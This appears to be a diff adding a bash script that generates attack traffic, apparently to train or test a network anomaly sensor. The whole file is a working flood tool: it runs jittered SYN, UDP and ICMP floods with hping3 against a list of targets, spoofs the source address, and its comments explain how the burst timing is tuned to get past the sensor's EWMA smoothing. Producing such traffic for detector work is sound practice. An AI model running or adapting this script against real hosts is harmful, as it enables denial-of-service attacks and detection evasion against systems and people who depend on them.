@@ -1,0 +1,67 @@
+#!/bin/bash
+# Single source, all protocols (SYN + UDP + ICMP), against all targets,
+# jittered, continuous. Same fix as attack_mp_jittered: varies burst
+# intensity instead of alternating burst with full silence, since a full
+# stop is what re-triggers the sensor's fast EWMA decay branch
+# (alpha=0.8 below 10% of the current rate) and flattens the smoothed
+# rate regardless of how sharp the raw packets are. See
+# docs/training.md#generator-timing-regularity and
+# stage1/src/analysis.rs's asymmetric EWMA update.
+#
+# Usage: ./attack_s_mp_jittered <source_ip> [targets_file] [duration_seconds]
+
+set -e
+SRC="$1"
+TARGETS_FILE="${2:-/tmp/targets.txt}"
+DURATION="${3:-150}"
+
+if [[ -z "$SRC" ]]; then
+    echo "Usage: $0 <source_ip> [targets_file] [duration]" >&2
+    exit 1
+fi
+
+mapfile -t TARGETS < "$TARGETS_FILE"
+PIDS=()
+
+jittered_worker() {
+    local dst_ip="$1" dst_port="$2" proto="$3"
+    local end=$(( $(date +%s) + DURATION ))
+    while [ "$(date +%s)" -lt "$end" ]; do
+        local count=$((RANDOM % 350 + 60))
+        local interval_us=$((RANDOM % 2500 + 300))
+
+        case "$proto" in
+            syn)
+                hping3 -S -p "$dst_port" -a "$SRC" -c "$count" -i "u${interval_us}" "$dst_ip" \
+                    >> "/tmp/jssmtmp_${dst_ip}_syn.log" 2>&1 || true
+                ;;
+            udp)
+                hping3 --udp -p "$dst_port" -a "$SRC" -c "$count" -i "u${interval_us}" "$dst_ip" \
+                    >> "/tmp/jssmtmp_${dst_ip}_udp.log" 2>&1 || true
+                ;;
+            icmp)
+                hping3 --icmp -a "$SRC" -c "$count" -i "u${interval_us}" "$dst_ip" \
+                    >> "/tmp/jssmtmp_${dst_ip}_icmp.log" 2>&1 || true
+                ;;
+        esac
+
+        sleep "$(awk -v min=0.05 -v max=0.6 'BEGIN{srand('"$RANDOM"'); print min+rand()*(max-min)}')"
+    done
+}
+
+for target in "${TARGETS[@]}"; do
+    dst_ip="${target%%:*}"
+    dst_port="${target##*:}"
+
+    jittered_worker "$dst_ip" "$dst_port" "syn" &
+    PIDS+=($!)
+    jittered_worker "$dst_ip" "$dst_port" "udp" &
+    PIDS+=($!)
+    jittered_worker "$dst_ip" "$dst_port" "icmp" &
+    PIDS+=($!)
+done
+
+echo "Started ${#PIDS[@]} jittered floods (3 protocols x ${#TARGETS[@]} targets) from single source ${SRC}."
+echo "Running for ${DURATION}s..."
+wait "${PIDS[@]}" 2>/dev/null || true
+echo "Done."
